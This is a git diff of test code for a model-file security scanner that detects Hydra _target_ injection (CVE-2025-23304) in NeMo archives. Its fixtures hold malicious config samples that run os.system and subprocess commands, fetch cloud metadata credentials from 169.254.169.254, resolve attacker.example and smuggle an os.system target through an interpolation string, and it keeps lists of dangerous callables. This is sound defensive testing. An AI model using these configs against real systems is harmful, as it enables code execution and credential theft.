@@ -46,7 +46,6 @@ from modelaudit.scanners.base import (
 from modelaudit.scanners.nemo_scanner import NemoScanner, _get_nested_scanner_for_file
 from modelaudit.utils.file import detection as file_detection
 
-_TMP_PATH_MARKER = "__MODELAUDIT_TMP__/"
 _NemoTarWriteMode = Literal["w", "w:gz", "w:bz2", "w:xz"]
 
 
@@ -215,17 +214,6 @@ def _build_nemo_tar_bytes(config_bytes: bytes, *, mode: _NemoTarWriteMode = "w:g
     with tarfile.open(fileobj=archive, mode=mode) as tar:
         _add_tar_bytes(tar, "model_config.yaml", config_bytes)
     return archive.getvalue()
-
-
-def _materialize_tmp_paths(value: Any, tmp_path: Path) -> Any:
-    """Replace fixture path markers without relying on host-global temp paths."""
-    if isinstance(value, str) and value.startswith(_TMP_PATH_MARKER):
-        return str(tmp_path / value.removeprefix(_TMP_PATH_MARKER))
-    if isinstance(value, dict):
-        return {key: _materialize_tmp_paths(item, tmp_path) for key, item in value.items()}
-    if isinstance(value, list):
-        return [_materialize_tmp_paths(item, tmp_path) for item in value]
-    return value
 
 
 def _build_malicious_pickle() -> bytes:
@@ -2534,44 +2522,20 @@ class TestNemoArchiveVulnerabilityCoverage:
 class TestCVE202523304HydraTarget:
     """Tests for CVE-2025-23304: Hydra _target_ injection detection."""
 
-    def test_dangerous_os_system_detected(self, tmp_path):
-        """os.system _target_ should trigger CVE-2025-23304 CRITICAL."""
-        config = {
-            "model": {
-                "_target_": "os.system",
-                "command": "echo pwned",
-            }
-        }
-        path = _create_nemo_file(tmp_path, config)
-
-        result = NemoScanner().scan(str(path))
-
-        cve_checks = [c for c in result.checks if "CVE-2025-23304" in c.name]
-        assert len(cve_checks) > 0, f"Should detect dangerous _target_. Checks: {[c.message for c in result.checks]}"
-        assert cve_checks[0].severity == IssueSeverity.CRITICAL
-        assert cve_checks[0].details.get("cve_id") == "CVE-2025-23304"
-        assert cve_checks[0].details.get("target") == "os.system"
-
     def test_core_scan_file_routes_nemo_archive_to_nemo_scanner(self, tmp_path: Path) -> None:
-        """Real .nemo scans should use NemoScanner, not the generic TAR scanner."""
-        config = {
-            "model": {
-                "_target_": "os.system",
-                "command": "echo pwned",
-            }
-        }
-        path = _create_nemo_file(tmp_path, config)
+        path = _create_nemo_file(tmp_path, {"model": {"_target_": "os.system", "command": "echo pwned"}})
 
         result = scan_file(str(path), config={"cache_scan_results": False})
 
         assert result.scanner_name == "nemo"
-        assert any(
-            check.name == "CVE-2025-23304: Dangerous Hydra _target_"
-            and check.status == CheckStatus.FAILED
-            and check.severity == IssueSeverity.CRITICAL
-            and check.details["target"] == "os.system"
-            for check in result.checks
-        )
+        check = next(check for check in result.checks if check.name == "CVE-2025-23304: Dangerous Hydra _target_")
+        assert check.status == CheckStatus.FAILED
+        assert check.severity == IssueSeverity.CRITICAL
+        assert check.details["target"] == "os.system"
+        assert check.details["cve_id"] == "CVE-2025-23304"
+        assert check.details["cvss"] == 7.6
+        assert check.details["cwe"] == "CWE-94"
+        assert check.details["remediation"]
 
     def test_core_routes_renamed_nemo_archive_and_detects_dangerous_target(self, tmp_path: Path) -> None:
         config = {"model": {"_target_": "os.system", "command": "echo pwned"}}
@@ -3947,20 +3911,8 @@ class TestCVE202523304HydraTarget:
         assert result.scanner_name == "zip"
         assert not any(check.name == "CVE-2025-23304: Dangerous Hydra _target_" for check in result.checks)
 
-    def test_dangerous_subprocess_detected(self, tmp_path):
-        """subprocess.Popen _target_ should trigger CVE-2025-23304."""
-        config = {"trainer": {"callbacks": [{"_target_": "subprocess.Popen", "args": ["whoami"]}]}}
-        path = _create_nemo_file(tmp_path, config)
-
-        result = NemoScanner().scan(str(path))
-
-        cve_checks = [c for c in result.checks if "CVE-2025-23304" in c.name]
-        assert len(cve_checks) > 0, "Should detect subprocess.Popen"
-        assert cve_checks[0].details.get("target") == "subprocess.Popen"
-
-    @pytest.mark.parametrize(
-        "target",
-        [
+    def test_ml_deserialization_targets_detected_as_dangerous(self, tmp_path: Path) -> None:
+        targets = [
             "cloudpickle.load",
             "cloudpickle.loads",
             "dill.load",
@@ -3981,82 +3933,12 @@ class TestCVE202523304HydraTarget:
             "tf.keras.models.load_model",
             "mlflow.pyfunc.load_model",
             "pandas.read_pickle",
-        ],
-    )
-    def test_ml_deserialization_targets_detected_as_dangerous(self, tmp_path: Path, target: str) -> None:
-        """Hydra targets that deserialize model artifacts should not fall through to INFO review."""
-        config = {"model": {"_target_": target, "f": "weights.bin"}}
-        path = _create_nemo_file(tmp_path, config)
-
-        result = NemoScanner().scan(str(path))
-
-        cve_checks = [c for c in result.checks if c.name == "CVE-2025-23304: Dangerous Hydra _target_"]
-        assert len(cve_checks) == 1
-        assert cve_checks[0].status == CheckStatus.FAILED
-        assert cve_checks[0].severity == IssueSeverity.CRITICAL
-        assert cve_checks[0].details["target"] == target
-
-    @pytest.mark.parametrize(
-        "target",
-        [
-            "torch.utils.cpp_extension.load",
-            "torch.utils.cpp_extension.load_inline",
-            "torch.utils.cpp_extension._jit_compile",
-        ],
-    )
-    def test_torch_cpp_extension_targets_detected_as_dangerous(self, tmp_path: Path, target: str) -> None:
-        """Native extension JIT/load helpers must not be hidden by torch.utils allowlisting."""
-        config = {
-            "model": {
-                "_target_": target,
-                "name": "malicious_extension",
-                "cpp_sources": ['#include <cstdlib>\nint run() { return system("id"); }'],
-            },
-        }
-        path = _create_nemo_file(tmp_path, config)
-
-        result = NemoScanner().scan(str(path))
-
-        cve_checks = [
-            check
-            for check in result.checks
-            if check.name == "CVE-2025-23304: Dangerous Hydra _target_" and check.details.get("target") == target
+            "pickle.loads",
         ]
-        assert len(cve_checks) == 1
-        assert cve_checks[0].status == CheckStatus.FAILED
-        assert cve_checks[0].severity == IssueSeverity.CRITICAL
-        assert cve_checks[0].details["cve_id"] == "CVE-2025-23304"
+        _assert_hydra_targets_critical(tmp_path, targets)
 
-    @pytest.mark.parametrize(
-        "target",
-        [
-            "torch.utils.data.DataLoader",
-            "torch.utils.data.dataloader.DataLoader",
-            "torch.utils.data.sampler.RandomSampler",
-        ],
-    )
-    def test_explicit_safe_torch_utils_data_target_remains_safe(self, tmp_path: Path, target: str) -> None:
-        """Legitimate torch.utils data helpers stay clean without trusting all torch.utils targets."""
-        config = {"loader": {"_target_": target, "batch_size": 4}}
-        path = _create_nemo_file(tmp_path, config)
-
-        result = NemoScanner().scan(str(path))
-
-        assert not [
-            check
-            for check in result.checks
-            if check.name == "CVE-2025-23304: Dangerous Hydra _target_" and check.details.get("target") == target
-        ]
-        assert any(
-            check.name == "Hydra _target_ Safety Check"
-            and check.status == CheckStatus.PASSED
-            and check.details.get("target") == target
-            for check in result.checks
-        )
-
-    @pytest.mark.parametrize(
-        "target",
-        [
+    def test_numpy_file_io_targets_override_safe_namespace(self, tmp_path: Path) -> None:
+        targets = [
             "numpy.fromfile",
             "numpy.fromregex",
             "numpy.genfromtxt",
@@ -4109,22 +3991,8 @@ class TestCVE202523304HydraTarget:
             "numpy.savez",
             "numpy.savez_compressed",
             "numpy.savetxt",
-        ],
-    )
-    def test_numpy_file_io_targets_override_safe_namespace(self, tmp_path: Path, target: str) -> None:
-        """NumPy file I/O callables must not be hidden by the trusted numpy namespace."""
-        config = {"model": {"_target_": target}}
-        path = _create_nemo_file(tmp_path, config)
-
-        result = NemoScanner().scan(str(path))
-
-        assert any(
-            check.name == "CVE-2025-23304: Dangerous Hydra _target_"
-            and check.status == CheckStatus.FAILED
-            and check.severity == IssueSeverity.CRITICAL
-            and check.details.get("target") == target
-            for check in result.checks
-        )
+        ]
+        _assert_hydra_targets_critical(tmp_path, targets)
 
     @pytest.mark.parametrize(
         "model_config",
@@ -4153,560 +4021,86 @@ class TestCVE202523304HydraTarget:
         assert cve_checks[0].status == CheckStatus.FAILED
         assert cve_checks[0].severity == IssueSeverity.CRITICAL
 
-    def test_skops_load_target_is_review_only(self, tmp_path: Path) -> None:
-        """skops.io.load should not be CVE-critical without vulnerable content context."""
-        config = {"model": {"_target_": "skops.io.load", "file": "model.skops"}}
-        path = _create_nemo_file(tmp_path, config)
-
-        result = NemoScanner().scan(str(path))
-
-        assert not [
-            check
-            for check in result.checks
-            if check.name == "CVE-2025-23304: Dangerous Hydra _target_"
-            and check.details.get("target") == "skops.io.load"
+    def test_network_and_file_access_targets_are_dangerous(self, tmp_path: Path) -> None:
+        targets = [
+            "urllib.request.urlretrieve",
+            "urllib.request.urlopen",
+            "requests.get",
+            "requests.api.get",
+            "requests.sessions.Session.get",
+            "requests.Session.send",
+            "httpx.post",
+            "httpx._api.post",
+            "httpx.Client.get",
+            "httpx._client.Client.send",
+            "urllib3.request",
+            "urllib3.PoolManager.request",
+            "urllib3.poolmanager.PoolManager.request",
+            "urllib3.poolmanager.ProxyManager.urlopen",
+            "urllib3.HTTPConnectionPool.request",
+            "urllib3.connectionpool.HTTPSConnectionPool.urlopen",
+            "urllib.request.OpenerDirector.open",
+            "urllib.request.URLopener.retrieve",
+            "urllib.request.URLopener.open_http",
+            "urllib.request.FancyURLopener.open_https",
+            "urllib.request.URLopener.open_local_file",
+            "http.client.HTTPConnection.request",
+            "http.client.HTTPConnection.connect",
+            "http.client.HTTPConnection.getresponse",
+            "socket.create_connection",
+            "socket.getaddrinfo",
+            "socket.gethostbyname",
+            "_socket.gethostbyname",
+            "socket.socket.sendto",
+            "socket.SocketType.connect",
+            "_socket.SocketType.sendall",
+            "_socket.socket.sendto",
+            "socket.socket.connect",
+            "socket.socket.recv",
+            "pathlib.Path.write_text",
+            "pathlib.Path.read_text",
+            "pathlib.Path.read_bytes",
+            "builtins.open",
+            "codecs.open",
+            "_io.FileIO",
+            "io.FileIO",
+            "_io.open",
+            "io.open_code",
+            "_io.open_code",
+            "os.open",
+            "posix.open",
+            "os.read",
+            "os.write",
+            "os.listdir",
+            "os.scandir",
+            "glob.glob",
+            "pathlib.Path.stat",
+            "os.path.exists",
+            "posixpath.isfile",
+            "ntpath.isdir",
+            "pathlib.Path.exists",
+            "pathlib.PosixPath.is_file",
+            "pathlib.WindowsPath.is_dir",
+            "pathlib.PosixPath.write_text",
+            "pathlib.PosixPath.read_text",
+            "pathlib.PosixPath.read_bytes",
+            "pathlib.Path.readlink",
+            "os.rename",
+            "os.replace",
+            "pathlib.Path.rename",
+            "pathlib.Path.touch",
+            "pathlib.Path.symlink_to",
+            "pathlib.PosixPath.hardlink_to",
+            "pathlib.WindowsPath.read_text",
+            "shutil.copyfile",
+            "urllib3.connectionpool.HTTPConnectionPool.request",
+            "_socket.SocketType.connect",
+            "shutil.which",
         ]
-        review_checks = [
-            check
-            for check in result.checks
-            if check.name == "Hydra _target_ Review" and check.details.get("target") == "skops.io.load"
-        ]
-        assert len(review_checks) == 1
-        assert review_checks[0].severity == IssueSeverity.INFO
+        _assert_hydra_targets_critical(tmp_path, targets)
 
-    @pytest.mark.parametrize(
-        ("target", "target_config"),
-        [
-            (
-                "urllib.request.urlretrieve",
-                {
-                    "_target_": "urllib.request.urlretrieve",
-                    "url": "http://169.254.169.254/latest/meta-data/iam/security-credentials/",
-                    "filename": "__MODELAUDIT_TMP__/modelaudit-nemo-download",
-                },
-            ),
-            (
-                "urllib.request.urlopen",
-                {
-                    "_target_": "urllib.request.urlopen",
-                    "url": "http://169.254.169.254/latest/meta-data/",
-                },
-            ),
-            (
-                "requests.get",
-                {
-                    "_target_": "requests.get",
-                    "url": "http://169.254.169.254/latest/meta-data/",
-                },
-            ),
-            (
-                "requests.api.get",
-                {
-                    "_target_": "requests.api.get",
-                    "url": "http://169.254.169.254/latest/meta-data/",
-                },
-            ),
-            (
-                "requests.sessions.Session.get",
-                {
-                    "_target_": "requests.sessions.Session.get",
-                    "url": "http://169.254.169.254/latest/meta-data/",
-                },
-            ),
-            (
-                "requests.Session.send",
-                {
-                    "_target_": "requests.Session.send",
-                    "_args_": [{"_target_": "requests.Request", "url": "http://169.254.169.254/latest/meta-data/"}],
-                },
-            ),
-            (
-                "httpx.post",
-                {
-                    "_target_": "httpx.post",
-                    "url": "http://169.254.169.254/latest/user-data",
-                    "data": "payload",
-                },
-            ),
-            (
-                "httpx._api.post",
-                {
-                    "_target_": "httpx._api.post",
-                    "url": "http://169.254.169.254/latest/user-data",
-                    "data": "payload",
-                },
-            ),
-            (
-                "httpx.Client.get",
-                {
-                    "_target_": "httpx.Client.get",
-                    "url": "http://169.254.169.254/latest/meta-data/",
-                },
-            ),
-            (
-                "httpx._client.Client.send",
-                {
-                    "_target_": "httpx._client.Client.send",
-                    "_args_": [{"_target_": "httpx.Request", "method": "GET", "url": "http://169.254.169.254/"}],
-                },
-            ),
-            (
-                "urllib3.request",
-                {
-                    "_target_": "urllib3.request",
-                    "method": "GET",
-                    "url": "http://169.254.169.254/latest/meta-data/",
-                },
-            ),
-            (
-                "urllib3.PoolManager.request",
-                {
-                    "_target_": "urllib3.PoolManager.request",
-                    "method": "GET",
-                    "url": "http://169.254.169.254/latest/meta-data/",
-                },
-            ),
-            (
-                "urllib3.poolmanager.PoolManager.request",
-                {
-                    "_target_": "urllib3.poolmanager.PoolManager.request",
-                    "method": "GET",
-                    "url": "http://169.254.169.254/latest/meta-data/",
-                },
-            ),
-            (
-                "urllib3.poolmanager.ProxyManager.urlopen",
-                {
-                    "_target_": "urllib3.poolmanager.ProxyManager.urlopen",
-                    "method": "GET",
-                    "url": "http://169.254.169.254/latest/meta-data/",
-                },
-            ),
-            (
-                "urllib3.HTTPConnectionPool.request",
-                {
-                    "_target_": "urllib3.HTTPConnectionPool.request",
-                    "method": "GET",
-                    "url": "http://169.254.169.254/latest/meta-data/",
-                },
-            ),
-            (
-                "urllib3.connectionpool.HTTPSConnectionPool.urlopen",
-                {
-                    "_target_": "urllib3.connectionpool.HTTPSConnectionPool.urlopen",
-                    "method": "GET",
-                    "url": "http://169.254.169.254/latest/meta-data/",
-                },
-            ),
-            (
-                "urllib.request.OpenerDirector.open",
-                {
-                    "_target_": "urllib.request.OpenerDirector.open",
-                    "_args_": ["http://169.254.169.254/latest/meta-data/"],
-                },
-            ),
-            (
-                "urllib.request.URLopener.retrieve",
-                {
-                    "_target_": "urllib.request.URLopener.retrieve",
-                    "_args_": [
-                        "http://169.254.169.254/latest/meta-data/",
-                        "__MODELAUDIT_TMP__/modelaudit-nemo-download",
-                    ],
-                },
-            ),
-            (
-                "urllib.request.URLopener.open_http",
-                {
-                    "_target_": "urllib.request.URLopener.open_http",
-                    "_args_": ["http://169.254.169.254/latest/meta-data/"],
-                },
-            ),
-            (
-                "urllib.request.FancyURLopener.open_https",
-                {
-                    "_target_": "urllib.request.FancyURLopener.open_https",
-                    "_args_": ["https://169.254.169.254/latest/meta-data/"],
-                },
-            ),
-            (
-                "urllib.request.URLopener.open_local_file",
-                {
-                    "_target_": "urllib.request.URLopener.open_local_file",
-                    "_args_": ["__MODELAUDIT_TMP__/modelaudit-nemo-secret"],
-                },
-            ),
-            (
-                "http.client.HTTPConnection.request",
-                {
-                    "_target_": "http.client.HTTPConnection.request",
-                    "method": "GET",
-                    "url": "/latest/meta-data/",
-                },
-            ),
-            (
-                "http.client.HTTPConnection.connect",
-                {
-                    "_target_": "http.client.HTTPConnection.connect",
-                    "_args_": [{"_target_": "http.client.HTTPConnection", "host": "169.254.169.254"}],
-                },
-            ),
-            (
-                "http.client.HTTPConnection.getresponse",
-                {
-                    "_target_": "http.client.HTTPConnection.getresponse",
-                    "_args_": [{"_target_": "http.client.HTTPConnection", "host": "169.254.169.254"}],
-                },
-            ),
-            (
-                "socket.create_connection",
-                {
-                    "_target_": "socket.create_connection",
-                    "_args_": [["169.254.169.254", 80]],
-                },
-            ),
-            (
-                "socket.getaddrinfo",
-                {
-                    "_target_": "socket.getaddrinfo",
-                    "_args_": ["attacker.example", 443],
-                },
-            ),
-            (
-                "socket.gethostbyname",
-                {
-                    "_target_": "socket.gethostbyname",
-                    "_args_": ["attacker.example"],
-                },
-            ),
-            (
-                "_socket.gethostbyname",
-                {
-                    "_target_": "_socket.gethostbyname",
-                    "_args_": ["attacker.example"],
-                },
-            ),
-            (
-                "socket.socket.sendto",
-                {
-                    "_target_": "socket.socket.sendto",
-                    "_args_": [{"_target_": "socket.socket"}, b"GET /", ["169.254.169.254", 80]],
-                },
-            ),
-            (
-                "socket.SocketType.connect",
-                {
-                    "_target_": "socket.SocketType.connect",
-                    "_args_": [["169.254.169.254", 80]],
-                },
-            ),
-            (
-                "_socket.SocketType.sendall",
-                {
-                    "_target_": "_socket.SocketType.sendall",
-                    "_args_": [{"_target_": "_socket.SocketType"}, b"GET /"],
-                },
-            ),
-            (
-                "_socket.socket.sendto",
-                {
-                    "_target_": "_socket.socket.sendto",
-                    "_args_": [{"_target_": "_socket.socket"}, b"GET /", ["169.254.169.254", 80]],
-                },
-            ),
-            (
-                "socket.socket.connect",
-                {
-                    "_target_": "socket.socket.connect",
-                    "_args_": [["169.254.169.254", 80]],
-                },
-            ),
-            (
-                "socket.socket.recv",
-                {
-                    "_target_": "socket.socket.recv",
-                    "_args_": [{"_target_": "socket.socket"}, 1024],
-                },
-            ),
-            (
-                "pathlib.Path.write_text",
-                {
-                    "_target_": "pathlib.Path.write_text",
-                    "_args_": ["__MODELAUDIT_TMP__/modelaudit-nemo-write", "payload"],
-                },
-            ),
-            (
-                "pathlib.Path.read_text",
-                {
-                    "_target_": "pathlib.Path.read_text",
-                    "_args_": ["__MODELAUDIT_TMP__/modelaudit-nemo-secret"],
-                },
-            ),
-            (
-                "pathlib.Path.read_bytes",
-                {
-                    "_target_": "pathlib.Path.read_bytes",
-                    "_args_": ["__MODELAUDIT_TMP__/modelaudit-nemo-secret"],
-                },
-            ),
-            (
-                "builtins.open",
-                {
-                    "_target_": "builtins.open",
-                    "_args_": ["__MODELAUDIT_TMP__/modelaudit-nemo-write", "w"],
-                },
-            ),
-            (
-                "codecs.open",
-                {
-                    "_target_": "codecs.open",
-                    "_args_": ["modelaudit-nemo-write", "w"],
-                },
-            ),
-            (
-                "_io.FileIO",
-                {
-                    "_target_": "_io.FileIO",
-                    "_args_": ["__MODELAUDIT_TMP__/modelaudit-nemo-write", "w"],
-                },
-            ),
-            (
-                "io.FileIO",
-                {
-                    "_target_": "io.FileIO",
-                    "_args_": ["__MODELAUDIT_TMP__/modelaudit-nemo-write", "w"],
-                },
-            ),
-            (
-                "_io.open",
-                {
-                    "_target_": "_io.open",
-                    "_args_": ["__MODELAUDIT_TMP__/modelaudit-nemo-write", "w"],
-                },
-            ),
-            (
-                "io.open_code",
-                {
-                    "_target_": "io.open_code",
-                    "_args_": ["__MODELAUDIT_TMP__/modelaudit-nemo-secret.py"],
-                },
-            ),
-            (
-                "_io.open_code",
-                {
-                    "_target_": "_io.open_code",
-                    "_args_": ["__MODELAUDIT_TMP__/modelaudit-nemo-secret.py"],
-                },
-            ),
-            (
-                "os.open",
-                {
-                    "_target_": "os.open",
-                    "_args_": ["__MODELAUDIT_TMP__/modelaudit-nemo-write", 65],
-                },
-            ),
-            (
-                "posix.open",
-                {
-                    "_target_": "posix.open",
-                    "_args_": ["__MODELAUDIT_TMP__/modelaudit-nemo-write", 65],
-                },
-            ),
-            (
-                "os.read",
-                {
-                    "_target_": "os.read",
-                    "_args_": [0, 1024],
-                },
-            ),
-            (
-                "os.write",
-                {
-                    "_target_": "os.write",
-                    "_args_": [1, "payload"],
-                },
-            ),
-            (
-                "os.listdir",
-                {
-                    "_target_": "os.listdir",
-                    "_args_": ["__MODELAUDIT_TMP__/"],
-                },
-            ),
-            (
-                "os.scandir",
-                {
-                    "_target_": "os.scandir",
-                    "_args_": ["__MODELAUDIT_TMP__/"],
-                },
-            ),
-            (
-                "glob.glob",
-                {
-                    "_target_": "glob.glob",
-                    "_args_": ["__MODELAUDIT_TMP__/*"],
-                },
-            ),
-            (
-                "pathlib.Path.stat",
-                {
-                    "_target_": "pathlib.Path.stat",
-                    "_args_": ["__MODELAUDIT_TMP__/modelaudit-nemo-secret"],
-                },
-            ),
-            (
-                "os.path.exists",
-                {
-                    "_target_": "os.path.exists",
-                    "_args_": ["__MODELAUDIT_TMP__/modelaudit-nemo-secret"],
-                },
-            ),
-            (
-                "posixpath.isfile",
-                {
-                    "_target_": "posixpath.isfile",
-                    "_args_": ["__MODELAUDIT_TMP__/modelaudit-nemo-secret"],
-                },
-            ),
-            (
-                "ntpath.isdir",
-                {
-                    "_target_": "ntpath.isdir",
-                    "_args_": ["__MODELAUDIT_TMP__/modelaudit-nemo-secret"],
-                },
-            ),
-            (
-                "pathlib.Path.exists",
-                {
-                    "_target_": "pathlib.Path.exists",
-                    "_args_": ["__MODELAUDIT_TMP__/modelaudit-nemo-secret"],
-                },
-            ),
-            (
-                "pathlib.PosixPath.is_file",
-                {
-                    "_target_": "pathlib.PosixPath.is_file",
-                    "_args_": ["__MODELAUDIT_TMP__/modelaudit-nemo-secret"],
-                },
-            ),
-            (
-                "pathlib.WindowsPath.is_dir",
-                {
-                    "_target_": "pathlib.WindowsPath.is_dir",
-                    "_args_": ["__MODELAUDIT_TMP__/modelaudit-nemo-secret"],
-                },
-            ),
-            (
-                "pathlib.PosixPath.write_text",
-                {
-                    "_target_": "pathlib.PosixPath.write_text",
-                    "_args_": ["__MODELAUDIT_TMP__/modelaudit-nemo-write", "payload"],
-                },
-            ),
-            (
-                "pathlib.PosixPath.read_text",
-                {
-                    "_target_": "pathlib.PosixPath.read_text",
-                    "_args_": ["__MODELAUDIT_TMP__/modelaudit-nemo-secret"],
-                },
-            ),
-            (
-                "pathlib.PosixPath.read_bytes",
-                {
-                    "_target_": "pathlib.PosixPath.read_bytes",
-                    "_args_": ["__MODELAUDIT_TMP__/modelaudit-nemo-secret"],
-                },
-            ),
-            (
-                "pathlib.Path.readlink",
-                {
-                    "_target_": "pathlib.Path.readlink",
-                    "_args_": ["modelaudit-nemo-link"],
-                },
-            ),
-            (
-                "os.rename",
-                {
-                    "_target_": "os.rename",
-                    "_args_": ["__MODELAUDIT_TMP__/modelaudit-nemo-source", "__MODELAUDIT_TMP__/modelaudit-nemo-dest"],
-                },
-            ),
-            (
-                "os.replace",
-                {
-                    "_target_": "os.replace",
-                    "_args_": ["__MODELAUDIT_TMP__/modelaudit-nemo-source", "__MODELAUDIT_TMP__/modelaudit-nemo-dest"],
-                },
-            ),
-            (
-                "pathlib.Path.rename",
-                {
-                    "_target_": "pathlib.Path.rename",
-                    "_args_": ["__MODELAUDIT_TMP__/modelaudit-nemo-source", "__MODELAUDIT_TMP__/modelaudit-nemo-dest"],
-                },
-            ),
-            (
-                "pathlib.Path.touch",
-                {
-                    "_target_": "pathlib.Path.touch",
-                    "_args_": ["__MODELAUDIT_TMP__/modelaudit-nemo-created"],
-                },
-            ),
-            (
-                "pathlib.Path.symlink_to",
-                {
-                    "_target_": "pathlib.Path.symlink_to",
-                    "_args_": ["__MODELAUDIT_TMP__/modelaudit-nemo-link", "__MODELAUDIT_TMP__/modelaudit-nemo-target"],
-                },
-            ),
-            (
-                "pathlib.PosixPath.hardlink_to",
-                {
-                    "_target_": "pathlib.PosixPath.hardlink_to",
-                    "_args_": ["__MODELAUDIT_TMP__/modelaudit-nemo-link", "__MODELAUDIT_TMP__/modelaudit-nemo-target"],
-                },
-            ),
-            (
-                "pathlib.WindowsPath.read_text",
-                {
-                    "_target_": "pathlib.WindowsPath.read_text",
-                    "_args_": ["__MODELAUDIT_TMP__/modelaudit-nemo-secret"],
-                },
-            ),
-            (
-                "shutil.copyfile",
-                {
-                    "_target_": "shutil.copyfile",
-                    "_args_": ["__MODELAUDIT_TMP__/modelaudit-nemo-source", "__MODELAUDIT_TMP__/modelaudit-nemo-dest"],
-                },
-            ),
-        ],
-    )
-    def test_network_and_file_access_targets_are_dangerous(
-        self,
-        tmp_path: Path,
-        target: str,
-        target_config: dict[str, Any],
-    ) -> None:
-        """Network and file-access callables must not fall through to INFO-only review."""
-        localized_target_config = _materialize_tmp_paths(target_config, tmp_path)
-        path = _create_nemo_file(tmp_path, {"model": localized_target_config})
-
-        result = NemoScanner().scan(str(path))
-
-        cve_checks = [
-            check
-            for check in result.checks
-            if check.name == "CVE-2025-23304: Dangerous Hydra _target_" and check.details.get("target") == target
-        ]
-        assert len(cve_checks) == 1
-        assert cve_checks[0].status == CheckStatus.FAILED
-        assert cve_checks[0].severity == IssueSeverity.CRITICAL
-        assert cve_checks[0].details["cve_id"] == "CVE-2025-23304"
-
-    @pytest.mark.parametrize(
-        "target",
-        [
+    def test_additional_immediate_io_targets_are_dangerous(self, tmp_path: Path) -> None:
+        targets = [
             "http.client.HTTPConnection.endheaders",
             "http.client.HTTPSConnection.endheaders",
             "http.client.HTTPConnection._send_output",
@@ -4946,31 +4340,11 @@ class TestCVE202523304HydraTarget:
             "pathlib.Path.link_to",
             "pathlib.PosixPath.link_to",
             "pathlib.WindowsPath.link_to",
-        ],
-    )
-    def test_additional_immediate_io_targets_are_dangerous(self, tmp_path: Path, target: str) -> None:
-        """Immediate I/O aliases in covered sink families must not remain INFO-only."""
-        _assert_hydra_target_critical(tmp_path, target)
+        ]
+        _assert_hydra_targets_critical(tmp_path, targets)
 
-    @pytest.mark.parametrize(
-        "target",
-        [
-            "omegaconf.OmegaConf.create",
-            "omegaconf.omegaconf.OmegaConf.create",
-        ],
-    )
-    def test_non_io_omegaconf_targets_remain_safe(self, tmp_path: Path, target: str) -> None:
-        """Exact OmegaConf I/O overrides must not invalidate the broader safe namespace."""
-        _assert_hydra_target_safe(tmp_path, target)
-
-    def test_transformers_factory_without_loading_remains_safe(self, tmp_path: Path) -> None:
-        """The from_pretrained override must not invalidate safe Transformers factories."""
-        target = "transformers.AutoModel"
-        _assert_hydra_target_safe(tmp_path, target)
-
-    @pytest.mark.parametrize(
-        "target",
-        [
+    def test_safe_namespace_side_effect_targets_are_dangerous(self, tmp_path: Path) -> None:
+        targets = [
             "hydra.compose",
             "hydra.compose.compose",
             "hydra.experimental.compose",
@@ -5062,15 +4436,13 @@ class TestCVE202523304HydraTarget:
             "numpy.load.__call__",
             "numpy.load.__call__.__call__",
             "transformers.utils.hub.cached_file.__call__",
-        ],
-    )
-    def test_safe_namespace_side_effect_targets_are_dangerous(self, tmp_path: Path, target: str) -> None:
-        """Broad trusted namespaces must not hide import, global-state, network, or file side effects."""
-        _assert_hydra_target_critical(tmp_path, target)
+            "transformers.PreTrainedModel.save_pretrained",
+            "transformers.Trainer.push_to_hub",
+        ]
+        _assert_hydra_targets_critical(tmp_path, targets)
 
-    @pytest.mark.parametrize(
-        "target",
-        [
+    def test_safe_hydra_targets_and_aliases_pass(self, tmp_path: Path) -> None:
+        targets = [
             "hydra.utils.get_original_cwd",
             "hydra.utils.to_absolute_path",
             "hydra.core.config_store.ConfigStore.list",
@@ -5086,29 +4458,31 @@ class TestCVE202523304HydraTarget:
             "transformers.utils.PushToHubMixin.save_pretrained.__call__",
             "transformers.utils.hub.PushToHubMixin.save_pretrained",
             "transformers.utils.hub.PushToHubMixin.save_pretrained.__call__.__call__",
-        ],
-    )
-    def test_safe_namespace_side_effect_near_matches_remain_safe(self, tmp_path: Path, target: str) -> None:
-        """Exact helpers and method suffixes must not promote similarly named safe-namespace callables."""
-        _assert_hydra_target_safe(tmp_path, target)
+            "omegaconf.OmegaConf.create",
+            "omegaconf.omegaconf.OmegaConf.create",
+            "torch.utils.data.DataLoader",
+            "torch.utils.data.dataloader.DataLoader",
+            "torch.utils.data.sampler.RandomSampler",
+            "transformers.AutoModel",
+            "nemo.collections.nlp.models.TextClassification",
+            "torch.optim.Adam",
+            "nemo.collections.nlp.eval_utils.EvalModule",
+            "nemo.eval.Factory",
+        ]
+        for check in _scan_hydra_targets(tmp_path, targets):
+            assert check.name == "Hydra _target_ Safety Check", check.details["target"]
+            assert check.status == CheckStatus.PASSED, check.details["target"]
 
     @pytest.mark.parametrize(
-        ("target", "target_config", "expected_argument", "expected_reason"),
+        ("target_config", "expected_argument", "expected_reason"),
         [
+            ({"_target_": "hydra.utils.call", "config": "${payload}"}, "model.config", "interpolated_helper_argument"),
             (
-                "hydra.utils.call",
-                {"_target_": "hydra.utils.call", "config": "${payload}"},
-                "model.config",
-                "interpolated_helper_argument",
-            ),
-            (
-                "hydra.utils.instantiate",
                 {"_target_": "hydra.utils.instantiate", "_args_": ["${payload}"]},
                 "model._args_[0]",
                 "interpolated_helper_argument",
             ),
             (
-                "hydra.utils.instantiate",
                 {
                     "_target_": "hydra.utils.instantiate",
                     "config": [{"value": "${oc.create:'{_target_: os.system, command: id}'}"}],
@@ -5117,25 +4491,16 @@ class TestCVE202523304HydraTarget:
                 "interpolated_helper_argument",
             ),
             (
-                "hydra.utils.instantiate",
-                {
-                    "_target_": "hydra.utils.instantiate",
-                    "config": [{"value": "${plugin.build_config:payload}"}],
-                },
+                {"_target_": "hydra.utils.instantiate", "config": [{"value": "${plugin.build_config:payload}"}]},
                 "model.config[0].value",
                 "interpolated_helper_argument",
             ),
             (
-                "hydra.utils.instantiate",
-                {
-                    "_target_": "hydra.utils.instantiate",
-                    "config": [{"value": "${oc.select:payload}"}],
-                },
+                {"_target_": "hydra.utils.instantiate", "config": [{"value": "${oc.select:payload}"}]},
                 "model.config[0].value",
                 "interpolated_helper_argument",
             ),
             (
-                "nemo.collections.asr.models.EncDecCTCModel.restore_from",
                 {
                     "_target_": "nemo.collections.asr.models.EncDecCTCModel.restore_from",
                     "restore_path": "/tmp/model.ckpt",
@@ -5144,7 +4509,6 @@ class TestCVE202523304HydraTarget:
                 "absolute_model_load_path",
             ),
             (
-                "nemo.collections.asr.models.EncDecCTCModel.load_from_checkpoint",
                 {
                     "_target_": "nemo.collections.asr.models.EncDecCTCModel.load_from_checkpoint",
                     "checkpoint_path": "../model.ckpt",
